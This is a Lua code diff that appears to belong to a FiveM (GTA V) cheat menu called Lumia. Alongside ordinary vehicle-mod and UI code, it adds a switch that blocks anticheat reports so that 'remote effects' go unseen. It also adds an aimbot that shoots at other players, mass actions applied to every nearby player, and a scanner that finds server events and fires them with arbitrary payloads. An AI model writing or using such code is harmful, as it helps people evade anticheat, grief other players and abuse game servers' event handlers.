+                            for k = 1, #tab.items do
+                                local item = tab.items[k]
+                                if type(item) == "table" and item.name == itemName then
+                                    return item
+                                end
+                            end
+                        end
+                    end
+                end
+            end
+        end
+        return nil
+    end
+
+    -- Existing rows own the tested path for primitives whose detection surface
+    -- is already covered elsewhere in the loader. The Lumia row stays a mirror:
+    -- it updates the canonical row value and lets that handler arm or disarm.
+    local function LFActivateRow(categoryName, tabName, itemName, value)
+        local row = LFFindRow(categoryName, tabName, itemName)
+        if not row or type(row.onClick) ~= "function" then return nil end
+        local ok, result = pcall(row.onClick, value)
+        if not ok then
+            -- The canonical handler may have already armed the primitive before
+            -- a non-critical branch failed (for example the optional solo-session
+            -- modifier). Treat the row as handled so the fallback does not arm a
+            -- second implementation over the first.
+            return true
+        end
+        if result == false then return false end
+        return true
+    end
+
+    -- Overlapping remote effects must not shorten each other's window. The
+    -- legacy rows each armed the outbound report choke with their own timeout,
+    -- so a later action could be cleared by an earlier deadline. One shared
+    -- deadline extends every hold and only the last timer clears it.
+    local acHoldUntil = 0
+    local function LFArmBlockAC(ms)
+        if type(_Stealth) ~= "table" then return end
+        local now = GetGameTimer()
+        local untilAt = now + math.max(250, tonumber(ms) or 5000)
+        if untilAt > acHoldUntil then acHoldUntil = untilAt end
+        _Stealth.blockAC = true
+        Citizen.SetTimeout(math.max(1, untilAt - now) + 250, function()
+            if type(_Stealth) ~= "table" then return end
+            if GetGameTimer() >= acHoldUntil and (_Stealth._acUsers or 0) <= 0 then
+                _Stealth.blockAC = false
+            end
+        end)
+    end
+
+    -- The freecam action lives in an earlier part of the loader and cannot
+    -- reach this chunk-local hold. Expose the same primitive so the targeted
+    -- black hole gets the same report choke as the Online row.
+    if type(Menu) == "table" then
+        Menu.__vgdArmBlockAC = LFArmBlockAC
+    end
+
+    local function LFCurrentVehicle()
+        local ped = PlayerPedId()
+        if not LFIsPed(ped) then return 0 end
+        local veh = GetVehiclePedIsIn(ped, false)
+        if veh ~= nil and veh ~= 0 and DoesEntityExist(veh) then return veh end
+        return 0
+    end
+
+    local function LFUnfreezeHandles()
+        if LF.freezeVehicle ~= 0 then
+            pcall(FreezeEntityPosition, LF.freezeVehicle, false)
+            LF.freezeVehicle = 0
+        end
+        if LF.freezeHandle ~= 0 then
+            pcall(FreezeEntityPosition, LF.freezeHandle, false)
+            LF.freezeHandle = 0
+        end
+    end
+
+    local function LFFreezeNow()
+        local ped = PlayerPedId()
+        if not LFIsPed(ped) then return false end
+
+        local dead = false
+        if type(IsPedDeadOrDying) == "function" then
+            local ok, value = pcall(IsPedDeadOrDying, ped, true)
+            dead = ok and value == true
+        end
+        if dead then
+            LFUnfreezeHandles()
+            if type(Menu) == "table" then Menu.__vgd_playerFreezeHold = false end
+            return false
+        end
+        if type(Menu) == "table" then Menu.__vgd_playerFreezeHold = true end
+
+        if LF.freezeHandle ~= 0 and LF.freezeHandle ~= ped then
+            LFUnfreezeHandles()
+            if type(Menu) == "table" then Menu.__vgd_playerFreezeHold = true end
+        end
+        LF.freezeHandle = ped
+        pcall(FreezeEntityPosition, ped, true)
+
+        local vehOk, veh = pcall(GetVehiclePedIsIn, ped, false)
+        if vehOk and type(veh) == "number" and veh ~= 0 and DoesEntityExist(veh) then
+            if LF.freezeVehicle ~= 0 and LF.freezeVehicle ~= veh then
+                pcall(FreezeEntityPosition, LF.freezeVehicle, false)
+            end
+            LF.freezeVehicle = veh
+            pcall(FreezeEntityPosition, veh, true)
+        elseif LF.freezeVehicle ~= 0 then
+            pcall(FreezeEntityPosition, LF.freezeVehicle, false)
+            LF.freezeVehicle = 0
+        end
+        return true
+    end
+
+    local function LFSetFreeze(value)
+        LF.self.freeze = value and true or false
+        if LF.self.freeze then
+            LFFreezeNow()
+        else
+            LFUnfreezeHandles()
+            if type(Menu) == "table" then Menu.__vgd_playerFreezeHold = false end
+        end
+        return LF.self.freeze
+    end
+
+    local function LFSelectedPed()
+        local sid = tonumber(Menu.SelectedPlayer)
+        if not sid or type(GetActivePlayers) ~= "function" then return 0 end
+        for _, player in ipairs(GetActivePlayers() or {}) do
+            if GetPlayerServerId(player) == sid then
+                local ped = GetPlayerPed(player)
+                if LFIsPed(ped) then return ped, player end
+            end
+        end
+        return 0
+    end
+
+    local function LFAllPlayers()
+        local out = {}
+        local me = PlayerPedId()
+        for _, player in ipairs(GetActivePlayers() or {}) do
+            local ped = GetPlayerPed(player)
+            if ped ~= me and LFIsPed(ped) and not IsPedDeadOrDying(ped, true) then
+                out[#out + 1] = { player = player, ped = ped }
+            end
+        end
+        return out
+    end
+
+    local function LFLoadModel(hash)
+        RequestModel(hash)
+        local deadline = GetGameTimer() + 3000
+        while not HasModelLoaded(hash) and GetGameTimer() < deadline do
+            Wait(10)
+        end
+        return HasModelLoaded(hash)
+    end
+
+    local function LFRestoreVehicle(veh)
+        if not LFIsPed(veh) then return end
+        pcall(SetEntityInvincible, veh, false)
+        pcall(SetVehicleTyresCanBurst, veh, true)
+        pcall(SetVehicleStrong, veh, false)
+        pcall(SetVehicleEngineCanDegrade, veh, true)
+        pcall(SetVehicleCanBeVisiblyDamaged, veh, true)
+        pcall(SetVehicleHasStrongAxles, veh, false)
+    end
+
+    local function LFRestoreVehicleVisibility(veh)
+        if LFIsPed(veh) then pcall(SetEntityVisible, veh, true, false) end
+    end
+
+    local function LFRestoreVehicleGravity(veh)
+        if LFIsPed(veh) then pcall(SetVehicleGravityAmount, veh, 9.8) end
+    end
+
+    -- Client-side weather and timecycle overrides are not networked. The
+    -- command is idempotent and the off path clears only our override, so a
+    -- server weather update after the toggle-off is never pinned.
+    local function LFRepairVehicle(veh)
+        if not LFIsPed(veh) then return false end
+        pcall(SetVehicleFixed, veh)
+        pcall(SetVehicleDeformationFixed, veh)
+        pcall(SetVehicleUndriveable, veh, false)
+        pcall(SetVehicleEngineHealth, veh, 1000.0)
+        pcall(SetVehicleBodyHealth, veh, 1000.0)
+        pcall(SetVehiclePetrolTankHealth, veh, 1000.0)
+        return true
+    end
+
+    local function LFSpawnVehicle(model, drive)
+        local hash = type(model) == "number" and model or GetHashKey(tostring(model or ""))
+        local label = type(model) == "number" and ("model_" .. tostring(model)) or tostring(model)
+        if hash == 0 then
+            LFNotify("Invalid vehicle model", LF_COLORS.red)
+            return false
+        end
+
+        local networked = true
+        if type(Menu.VgdLocalEntityMode) == "function" then
+            networked = not Menu.VgdLocalEntityMode()
+        end
+        if type(Menu.VehicleVerdict) == "function" then
+            local verdictOk, verdict = pcall(Menu.VehicleVerdict, hash)
+            if verdictOk and verdict == "blocked" then
+                LFNotify("Model blocked by the vehicle policy", LF_COLORS.red)
+                return false
+            end
+            if verdictOk and verdict == "local" then networked = false end
+        end
+        if networked then
+            local now = GetGameTimer()
+            if Menu._lastVehicleAt and now - Menu._lastVehicleAt < 6000 then
+                networked = false
+            else
+                Menu._lastVehicleAt = now
+            end
+        end
+        if networked and type(Menu.VgdNetworkToken) == "function"
+            and not Menu.VgdNetworkToken() then
+            networked = false
+            Menu._lastVehicleAt = 0
+        end
+
+        if not LFLoadModel(hash) then
+            SetModelAsNoLongerNeeded(hash)
+            LFNotify("Vehicle model unavailable: " .. label, LF_COLORS.red)
+            return false
+        end
+        local ped = PlayerPedId()
+        local coords = GetEntityCoords(ped)
+        local heading = GetEntityHeading(ped)
+        local x = coords.x + math.sin(math.rad(heading)) * 3.0
+        local y = coords.y + math.cos(math.rad(heading)) * 3.0
+        local z = coords.z
+        local ok, hit, gz = pcall(GetGroundZFor_3dCoord, x, y, z + 10.0, false)
+        if ok and hit and type(gz) == "number" then z = gz + 0.5 end
+        local veh = CreateVehicle(hash, x, y, z, heading, networked, false)
+        SetModelAsNoLongerNeeded(hash)
+        if not LFIsPed(veh) then
+            LFNotify("Vehicle creation failed", LF_COLORS.red)
+            return false
+        end
+        if networked then
+            SetEntityAsMissionEntity(veh, true, true)
+            if type(Menu.EnsureNetworked) == "function" then
+                pcall(Menu.EnsureNetworked, veh)
+            end
+        end
+        SetVehicleHasBeenOwnedByPlayer(veh, true)
+        SetVehicleNeedsToBeHotwired(veh, false)
+        SetVehicleOnGroundProperly(veh)
+        SetVehicleEngineOn(veh, true, true, false)
+        if drive then
+            Wait(250)
+            if LFIsPed(veh) then
+                TaskWarpPedIntoVehicle(PlayerPedId(), veh, -1)
+            end
+        end
+        LFNotify("Spawned " .. label, LF_COLORS.green)
+        return true
+    end
+
+    local function LFSetModel(model)
+        if IsPedInAnyVehicle(PlayerPedId(), false) then
+            LFNotify("Exit the vehicle before changing model", LF_COLORS.blue)
+            return false
+        end
+        local hash = GetHashKey(tostring(model or ""))
+        if hash == 0 then
+            LFNotify("Invalid model", LF_COLORS.red)
+            return false
+        end
+        Citizen.CreateThread(function()
+            if not LFLoadModel(hash) then
+                SetModelAsNoLongerNeeded(hash)
+                LFNotify("Model unavailable: " .. tostring(model), LF_COLORS.red)
+                return
+            end
+            SetPlayerModel(PlayerId(), hash)
+            SetModelAsNoLongerNeeded(hash)
+            Wait(250)
+            LFNotify("Model applied: " .. tostring(model), LF_COLORS.green)
+        end)
+        return true
+    end
+
+    local function LFApplyPreset(kind)
+        if IsPedInAnyVehicle(PlayerPedId(), false) then
+            LFNotify("Exit the vehicle before changing model", LF_COLORS.blue)
+            return
+        end
+        Citizen.CreateThread(function()
+            local model = kind == "arjun" and "a_m_m_hasjew_01" or "mp_m_freemode_01"
+            local hash = GetHashKey(model)
+            if not LFLoadModel(hash) then
+                SetModelAsNoLongerNeeded(hash)
+                LFNotify("Preset model unavailable", LF_COLORS.red)
+                return
+            end
+            SetPlayerModel(PlayerId(), hash)
+            SetModelAsNoLongerNeeded(hash)
+            Wait(250)
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then
+                LFNotify("Preset ped unavailable", LF_COLORS.red)
+                return
+            end
+            if kind == "arjun" then
+                pcall(ClearPedProp, ped, 0)
+                pcall(SetPedPropIndex, ped, 0, 0, 0, true)
+                LFNotify("Arjun preset applied", LF_COLORS.green)
+                return
+            end
+            local hair = kind == "chad" and 17 or 13
+            local pants = kind == "chad" and 1 or 2
+            local shoes = kind == "chad" and 5 or 6
+            local glasses = kind == "chad" and 7 or 4
+            pcall(SetPedHeadBlendData, ped, 0, 2, 6, 5, 5, 5, 1.0, 1.0, 1.0, true)
+            pcall(SetPedHeadOverlay, ped, 1, 10, 0.6)
+            pcall(SetPedHeadOverlayColor, ped, 1, 1, 14, 10)
+            pcall(SetPedHeadOverlay, ped, 2, 3, 1.0)
+            pcall(SetPedHeadOverlayColor, ped, 2, 1, 15, 15)
+            pcall(SetPedComponentVariation, ped, 2, hair, 0, 2)
+            pcall(SetPedHairColor, ped, 15, 7)
+            pcall(SetPedPropIndex, ped, 1, 7, glasses, true)
+            pcall(ClearPedProp, ped, 0)
+            pcall(ClearPedProp, ped, 2)
+            pcall(ClearPedProp, ped, 6)
+            pcall(SetPedComponentVariation, ped, 7, 0, 0, 2)
+            pcall(SetPedComponentVariation, ped, 9, 0, 0, 2)
+            pcall(SetPedComponentVariation, ped, 1, 0, 0, 2)
+            pcall(SetPedComponentVariation, ped, 6, 16, shoes, 2)
+            pcall(SetPedComponentVariation, ped, 4, 16, pants, 2)
+            pcall(SetPedComponentVariation, ped, 3, 15, 0, 2)
+            pcall(SetPedComponentVariation, ped, 11, 15, 0, 2)
+            pcall(SetPedComponentVariation, ped, 8, 15, 0, 2)
+            LFNotify(kind == "chad" and "Chad preset applied" or "Kyler preset applied",
+                LF_COLORS.green)
+        end)
+    end
+
+    local function LFModLabels()
+        local out = {}
+        for i = 1, #LF_LSC_MODS do out[i] = LF_LSC_MODS[i][1] end
+        return out
+    end
+
+    local function LFPaintLabels()
+        local out = {}
+        for i = 1, #LF_PAINT do out[i] = LF_PAINT[i][1] end
+        return out
+    end
+
+    local function LFTintLabels()
+        local out = {}
+        for i = 1, #LF_TINTS do out[i] = LF_TINTS[i][1] end
+        return out
+    end
+
+    local function LFWheelLabels()
+        local out = {}
+        for i = 1, #LF_WHEELS do out[i] = LF_WHEELS[i][1] end
+        return out
+    end
+
+    local function LFNeonLabels()
+        local out = {}
+        for i = 1, #LF_NEON do out[i] = LF_NEON[i][1] end
+        return out
+    end
+
+    local function LFWeaponLabels()
+        local out = {}
+        for i = 1, #LF_WEAPONS do out[i] = LF_WEAPONS[i][1] end
+        return out
+    end
+
+    local function LFVehicleLabels()
+        local out = {}
+        for i = 1, #LF_VEHICLES do out[i] = LF_VEHICLES[i][1] end
+        return out
+    end
+
+    local function LFModelLabels()
+        local out = {}
+        for i = 1, #LF_MODELS do out[i] = LF_MODELS[i][1] end
+        return out
+    end
+
+    local function LFApplyMod()
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        local cat = LF_LSC_MODS[LF.items.lscCategory and LF.items.lscCategory.selected or 1]
+        if not cat then return false end
+        local countOk, count = pcall(GetNumVehicleMods, veh, cat[2])
+        if not countOk or type(count) ~= "number" or count <= 0 then
+            LFNotify(cat[1] .. ": no mods on this vehicle", LF_COLORS.grey)
+            return false
+        end
+        local index = math.floor((LF.items.lscMod and LF.items.lscMod.value or 0) + 0.5)
+        index = math.max(0, math.min(index, count - 1))
+        pcall(SetVehicleModKit, veh, 0)
+        pcall(SetVehicleMod, veh, cat[2], index,
+            LF.items.customTires and LF.items.customTires.value == true)
+        if LF.items.lscMod then LF.items.lscMod.value = index end
+        LFNotify(("%s = %d/%d"):format(cat[1], index, count - 1), LF_COLORS.green)
+        return true
+    end
+
+    local function LFRandomMod()
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        local cat = LF_LSC_MODS[LF.items.lscCategory and LF.items.lscCategory.selected or 1]
+        if not cat then return false end
+        local countOk, count = pcall(GetNumVehicleMods, veh, cat[2])
+        if not countOk or type(count) ~= "number" or count <= 0 then
+            LFNotify(cat[1] .. ": no mods on this vehicle", LF_COLORS.grey)
+            return false
+        end
+        local index = math.random(0, count - 1)
+        pcall(SetVehicleModKit, veh, 0)
+        pcall(SetVehicleMod, veh, cat[2], index,
+            LF.items.customTires and LF.items.customTires.value == true)
+        if LF.items.lscMod then LF.items.lscMod.value = index end
+        LFNotify(("%s = %d"):format(cat[1], index), LF_COLORS.green)
+        return true
+    end
+
+    local function LFClearMod()
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        local cat = LF_LSC_MODS[LF.items.lscCategory and LF.items.lscCategory.selected or 1]
+        if not cat then return false end
+        pcall(SetVehicleModKit, veh, 0)
+        pcall(SetVehicleMod, veh, cat[2], -1, false)
+        LFNotify("Removed " .. cat[1], LF_COLORS.green)
+        return true
+    end
+
+    local function LFMaxPerformance()
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        pcall(SetVehicleModKit, veh, 0)
+        local mods = { 11, 12, 13, 15, 16 }
+        for i = 1, #mods do
+            local ok, count = pcall(GetNumVehicleMods, veh, mods[i])
+            if ok and type(count) == "number" and count > 0 then
+                pcall(SetVehicleMod, veh, mods[i], count - 1, false)
+            end
+        end
+        pcall(ToggleVehicleMod, veh, 18, true)
+        pcall(ToggleVehicleMod, veh, 22, true)
+        LFNotify("Max performance applied", LF_COLORS.green)
+        return true
+    end
+
+    local function LFApplyPaint()
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        local primary = LF_PAINT[LF.items.paintPrimary and LF.items.paintPrimary.selected or 1]
+        local secondary = LF_PAINT[LF.items.paintSecondary and LF.items.paintSecondary.selected or 1]
+        if not primary or not secondary then return false end
+        pcall(SetVehicleColours, veh, primary[2], secondary[2])
+        pcall(SetVehicleExtraColours, veh, secondary[2], secondary[2])
+        LFNotify("Paint applied", LF_COLORS.green)
+        return true
+    end
+
+    local function LFApplyTint()
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        local tint = LF_TINTS[LF.items.tint and LF.items.tint.selected or 1]
+        if not tint then return false end
+        pcall(SetVehicleWindowTint, veh, tint[2])
+        LFNotify("Window tint: " .. tint[1], LF_COLORS.green)
+        return true
+    end
+
+    local function LFApplyWheels()
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        local wheel = LF_WHEELS[LF.items.wheelType and LF.items.wheelType.selected or 1]
+        if not wheel then return false end
+        pcall(SetVehicleModKit, veh, 0)
+        pcall(SetVehicleWheelType, veh, wheel[2])
+        LFNotify("Wheel type: " .. wheel[1], LF_COLORS.green)
+        return true
+    end
+
+    local function LFSetNeon(veh, on)
+        if not LFIsPed(veh) then return end
+        for i = 0, 3 do
+            pcall(SetVehicleNeonLightEnabled, veh, i, on and true or false)
+        end
+        if on then
+            local colour = LF_NEON[LF.items.neonColour and LF.items.neonColour.selected or 1]
+            if colour then
+                pcall(SetVehicleNeonLightsColour, veh, colour[2], colour[3], colour[4])
+            end
+        end
+    end
+
+    local function LFApplyNeonColour()
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        LFSetNeon(veh, true)
+        LFNotify("Neon colour applied", LF_COLORS.green)
+        return true
+    end
+
+    local function LFToggleVehicleMod(modType, value)
+        local veh = LFCurrentVehicle()
+        if veh == 0 then
+            LFNotify("Enter a vehicle", LF_COLORS.blue)
+            return false
+        end
+        pcall(SetVehicleModKit, veh, 0)
+        pcall(ToggleVehicleMod, veh, modType, value and true or false)
+        return true
+    end
+
+    local function LFAimFov()
+        return LF.aim.fov or 35.0
+    end
+
+    local function LFFindTarget()
+        local ped = PlayerPedId()
+        if not LFIsPed(ped) then return 0 end
+        local cam = GetGameplayCamCoord()
+        local dir = O.rotToDir(GetGameplayCamRot(2))
+        local bone = LF.aimBones[LF.items.aimBone and LF.items.aimBone.selected or 1] or 31086
+        local fov = math.rad(LFAimFov())
+        local maxDist = LF.aim.dist or 250.0
+        local best, bestScore = 0, 1.0e9
+
+        local function consider(tped)
+            if tped == ped or not LFIsPed(tped) or IsPedDeadOrDying(tped, true) then return end
+            local ok, tpos = pcall(GetPedBoneCoords, tped, bone, 0.0, 0.0, 0.0)
+            if not ok or not tpos then return end
+            local dx = tpos.x - cam.x
+            local dy = tpos.y - cam.y
+            local dz = tpos.z - cam.z
+            local dist = math.sqrt(dx * dx + dy * dy + dz * dz)
+            if dist <= 0.1 or dist > maxDist then return end
+            local dot = (dx * dir.x + dy * dir.y + dz * dir.z) / dist
+            dot = math.max(-1.0, math.min(1.0, dot))
+            local angle = math.acos(dot)
+            if angle > fov then return end
+            if LF.aim.visible then
+                local rayOk, ray = pcall(StartShapeTestRay,
+                    cam.x, cam.y, cam.z, tpos.x, tpos.y, tpos.z,
+                    1 | 16, ped, 7)
+                if rayOk and ray then
+                    local hitOk, _, hit, _, _, entityHit =
+                        pcall(GetShapeTestResult, ray)
+                    if hitOk and hit == 1 and entityHit ~= tped then
+                        -- A player in a vehicle is hit through the vehicle
+                        -- entity. That is clear LOS, not an occluder.
+                        local targetVehicle = GetVehiclePedIsIn(tped, false)
+                        if targetVehicle == 0 or entityHit ~= targetVehicle then
+                            return
+                        end
+                    end
+                end
+            end
+            local score = angle * 1000.0 + dist * 0.01
+            if score < bestScore then
+                bestScore = score
+                best = tped
+            end
+        end
+
+        if LF.aim.targetPlayers then
+            for _, player in ipairs(GetActivePlayers() or {}) do
+                consider(GetPlayerPed(player))
+            end
+        end
+
+        if LF.aim.targetPeds then
+            local poolOk, pool = pcall(GetGamePool, "CPed")
+            if poolOk and type(pool) == "table" then
+                local limit = math.min(#pool, 200)
+                for i = 1, limit do
+                    local tped = pool[i]
+                    if not IsPedAPlayer(tped) then consider(tped) end
+                end
+            end
+        end
+
+        return best
+    end
+
+    local function LFFireAt(target, weaponOverride, boneOverride, damage)
+        local ped = PlayerPedId()
+        if not LFIsPed(ped) or not LFIsPed(target) or target == ped then return false end
+        if IsPedDeadOrDying(target, true) then return false end
+        local weapon = weaponOverride or GetSelectedPedWeapon(ped)
+        if not weapon or weapon == 0 or weapon == GetHashKey("WEAPON_UNARMED") then
+            local now = GetGameTimer()
+            if now - LF.aim.lastNoWeaponAt > 3000 then
+                LF.aim.lastNoWeaponAt = now
+                LFNotify("Equip a firearm first", LF_COLORS.blue)
+            end
+            return false
+        end
+        local bone = boneOverride
+            or LF.aimBones[LF.items.aimBone and LF.items.aimBone.selected or 1]
+            or 31086
+        local ok, targetPos = pcall(GetPedBoneCoords, target, bone, 0.0, 0.0, 0.0)
+        if not ok or not targetPos then return false end
+        local origin = GetOffsetFromEntityInWorldCoords(ped, 0.5, 1.0, 0.55)
+        local fired = pcall(ShootSingleBulletBetweenCoords,
+            origin.x, origin.y, origin.z,
+            targetPos.x, targetPos.y, targetPos.z,
+            damage or 50.0, false, weapon, ped, true, true, 1000.0)
+        return fired
+    end
+
+    local function LFRefillAmmo()
+        local ped = PlayerPedId()
+        if not LFIsPed(ped) then return end
+        local weapon = GetSelectedPedWeapon(ped)
+        local unarmed = GetHashKey("WEAPON_UNARMED")
+        if weapon == 0 or weapon == unarmed then return end
+        local ok, _, maxAmmo = pcall(GetMaxAmmo, ped, weapon)
+        if not ok or type(maxAmmo) ~= "number" or maxAmmo <= 0 then return end
+        local held = GetAmmoInPedWeapon(ped, weapon) or 0
+        if held < maxAmmo then pcall(SetPedAmmo, ped, weapon, maxAmmo) end
+        local clipOk, _, clip = pcall(GetAmmoInClip, ped, weapon)
+        if clipOk and (clip or 0) < maxAmmo then
+            pcall(SetAmmoInClip, ped, weapon, maxAmmo)
+        end
+    end
+
+    local function LFDrawToasts()
+        local style = Menu.__vgdNotice
+        if type(style) ~= "table" then return end
+        if type(style.renderQueue) == "function" then
+            style.renderQueue(GetGameTimer())
+        elseif type(style.render) == "function" then
+            style.render(LF.toasts, GetGameTimer())
+        end
+    end
+
+    local function LFRunMenuAction(name, needTarget, ...)
+        if type(LF.ExtraGate) == "function" and not LF.ExtraGate() then
+            return false
+        end
+        if needTarget and LFSelectedPed() == 0 then
+            LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+            return false
+        end
+        local fn = Menu[name]
+        if type(fn) ~= "function" then
+            LFNotify("Unavailable: " .. name, LF_COLORS.red)
+            return false
+        end
+        local ok, err = pcall(fn, ...)
+        if not ok then
+            O.log("lumia action %s: %s", name, tostring(err))
+            LFNotify("Action failed: " .. name, LF_COLORS.red)
+        end
+        return ok
+    end
+
+    local function LFMassAction(handler)
+        local targets = LFAllPlayers()
+        if #targets == 0 then
+            LFNotify("No players in range", LF_COLORS.blue)
+            return
+        end
+        Citizen.CreateThread(function()
+            for i = 1, #targets do
+                local ped = targets[i].ped
+                if LFIsPed(ped) and not IsPedDeadOrDying(ped, true) then
+                    pcall(handler, ped)
+                end
+                Wait(90)
+            end
+        end)
+        LFNotify(("Mass action: %d player(s)"):format(#targets), LF_COLORS.green)
+    end
+
+    local function LFScanEvents()
+        if type(Susano) ~= "table" or type(Susano.GetAllEvent) ~= "function" then
+            LFNotify("Event discovery unavailable", LF_COLORS.red)
+            return
+        end
+        local ok, list = pcall(Susano.GetAllEvent)
+        if not ok or type(list) ~= "table" then
+            LFNotify("Event scan failed", LF_COLORS.red)
+            return
+        end
+        local names, seen = {}, {}
+        for i = 1, #list do
+            local entry = list[i]
+            local name = type(entry) == "table" and entry.event or entry
+            if type(name) == "string" and name ~= "" and not seen[name] then
+                seen[name] = true
+                names[#names + 1] = name
+            end
+        end
+        table.sort(names)
+        LF.eventNames = names
+        local options = {}
+        for i = 1, math.min(#names, 150) do options[i] = names[i] end
+        if #options == 0 then options[1] = "No events" end
+        if LF.items.eventSelect then
+            LF.items.eventSelect.options = options
+            LF.items.eventSelect.selected = 1
+        end
+        LFNotify(("%d event(s) discovered"):format(#names), LF_COLORS.green)
+    end
+
+    local function LFSendSelectedEvent(payload)
+        local item = LF.items.eventSelect
+        if not item or not item.options then
+            LFNotify("Scan events first", LF_COLORS.blue)
+            return false
+        end
+        local name = item.options[item.selected or 1]
+        if not name or name == "No events" then
+            LFNotify("Scan events first", LF_COLORS.blue)
+            return false
+        end
+        local args = {}
+        if type(payload) == "string" and payload ~= "" then args[1] = payload end
+        if type(LF.UDTriggerSend) == "function" then
+            return LF.UDTriggerSend(name, args)
+        end
+        if type(TriggerServerEvent) == "function" then
+            local ok
+            if #args > 0 then
+                ok = pcall(TriggerServerEvent, name, args[1])
+            else
+                ok = pcall(TriggerServerEvent, name)
+            end
+            if ok then
+                LFNotify("Event sent: " .. name, LF_COLORS.green)
+                return true
+            end
+        end
+        LFNotify("Event send failed", LF_COLORS.red)
+        return false
+    end
+
+    function LF.Distance(a, b)
+        if not a or not b then return 9999.0 end
+        local dx = (a.x or 0.0) - (b.x or 0.0)
+        local dy = (a.y or 0.0) - (b.y or 0.0)
+        local dz = (a.z or 0.0) - (b.z or 0.0)
+        return math.sqrt(dx * dx + dy * dy + dz * dz)
+    end
+
+    function LF.GroundZ(x, y, z)
+        local ok, hit, ground = pcall(GetGroundZFor_3dCoord, x, y, z + 20.0, false)
+        if ok and hit and type(ground) == "number" then return ground + 0.5 end
+        return z
+    end
+
+    function LF.SqlEscape(value)
+        return tostring(value or ""):gsub("'", "''")
+    end
+
+    function LF.Number(value, fallback, minimum, maximum)
+        local n = tonumber(value)
+        if not n then return fallback end
+        if minimum and n < minimum then n = minimum end
+        if maximum and n > maximum then n = maximum end
+        return n
+    end
+
+    LF.prompt = LF.prompt or {
+        active = false,
+        keys = {},
+        text = "",
+    }
+
+    function LF.PromptRawDown(code)
+        if type(Susano) ~= "table" or type(Susano.GetAsyncKeyState) ~= "function" then
+            return false
+        end
+        local ok, down = pcall(Susano.GetAsyncKeyState, code)
+        if not ok then return false end
+        return down == true or down == 1
+    end
+
+    function LF.PromptRawActive(code)
+        if type(Susano) ~= "table" or type(Susano.GetAsyncKeyState) ~= "function" then
+            return false
+        end
+        local ok, down, pressed = pcall(Susano.GetAsyncKeyState, code)
+        if not ok then return false end
+        return down == true or down == 1 or pressed == true or pressed == 1
+    end
+
+    function LF.PromptEdge(code)
+        if type(Susano) ~= "table" or type(Susano.GetAsyncKeyState) ~= "function" then
+            return false
+        end
+        local ok, down, pressed = pcall(Susano.GetAsyncKeyState, code)
+        if not ok then return false end
+        down = down == true or down == 1
+        pressed = pressed == true or pressed == 1
+        local was = LF.prompt.keys[code] == true
+        LF.prompt.keys[code] = down
+        return (pressed or down) and not was
+    end
+
+    function LF.PromptFill(x, y, width, height, r, g, b, a, radius)
+        if type(Susano) == "table" and type(Susano.DrawRectFilled) == "function" then
+            Susano.DrawRectFilled(x, y, width, height, r / 255.0, g / 255.0, b / 255.0, a or 1.0, radius or 0)
+            return
+        end
+        local previous = Menu.DrawAlpha
+        Menu.DrawAlpha = 1.0
+        if type(Menu.DrawRoundedRect) == "function" then
+            Menu.DrawRoundedRect(x, y, width, height, r, g, b, math.floor((a or 1.0) * 255), radius or 0)
+        elseif type(Menu.DrawRect) == "function" then
+            Menu.DrawRect(x, y, width, height, r, g, b, math.floor((a or 1.0) * 255))
+        end
+        Menu.DrawAlpha = previous
+    end
+
+    function LF.PromptText(x, y, text, size, r, g, b, a)
+        if type(Susano) == "table" and type(Susano.DrawText) == "function" then
+            Susano.DrawText(x, y, tostring(text), size, r / 255.0, g / 255.0, b / 255.0, a or 1.0)
+            return
+        end
+        local previous = Menu.DrawAlpha
+        Menu.DrawAlpha = 1.0
+        if type(Menu.DrawText) == "function" then
+            Menu.DrawText(x, y, tostring(text), size, r / 255.0, g / 255.0, b / 255.0, a or 1.0)
+        end
+        Menu.DrawAlpha = previous
+    end
+
+    function LF.PromptWidth(text, size)
+        if type(Susano) == "table" and type(Susano.GetTextWidth) == "function" then
+            local ok, width = pcall(Susano.GetTextWidth, tostring(text), size)
+            if ok and type(width) == "number" then return width end
+        end
+        return #tostring(text) * size * 0.55
+    end
+
+    function LF.PromptDraw()
+        local prompt = LF.prompt
+        local screenWidth, screenHeight = 1920, 1080
+        if type(Susano) == "table" then
+            if type(Susano.GetScreenWidth) == "function" then
+                local ok, width = pcall(Susano.GetScreenWidth)
+                if ok and type(width) == "number" then screenWidth = width end
+            end
+            if type(Susano.GetScreenHeight) == "function" then
+                local ok, height = pcall(Susano.GetScreenHeight)
+                if ok and type(height) == "number" then screenHeight = height end
+            end
+        end
+
+        LF.PromptFill(0, 0, screenWidth, screenHeight, 0, 0, 0, 0.55, 0)
+
+        local panelWidth, panelHeight = 390, 154
+        local panelX = (screenWidth - panelWidth) / 2
+        local panelY = (screenHeight - panelHeight) / 2
+        LF.PromptFill(panelX - 1, panelY - 1, panelWidth + 2, panelHeight + 2, 76, 143, 88, 1.0, 7)
+        LF.PromptFill(panelX, panelY, panelWidth, panelHeight, 16, 16, 20, 1.0, 6)
+
+        local title = tostring(prompt.title or "Input")
+        local titleWidth = LF.PromptWidth(title, 20)
+        LF.PromptText(panelX + (panelWidth - titleWidth) / 2, panelY + 14, title, 20, 255, 255, 255, 1.0)
+        LF.PromptText(panelX + 20, panelY + 45, tostring(prompt.subtitle or "Enter text"), 14, 190, 190, 200, 1.0)
+
+        local boxX, boxY = panelX + 20, panelY + 70
+        local boxWidth, boxHeight = panelWidth - 40, 30
+        LF.PromptFill(boxX - 1, boxY - 1, boxWidth + 2, boxHeight + 2, 52, 52, 58, 1.0, 4)
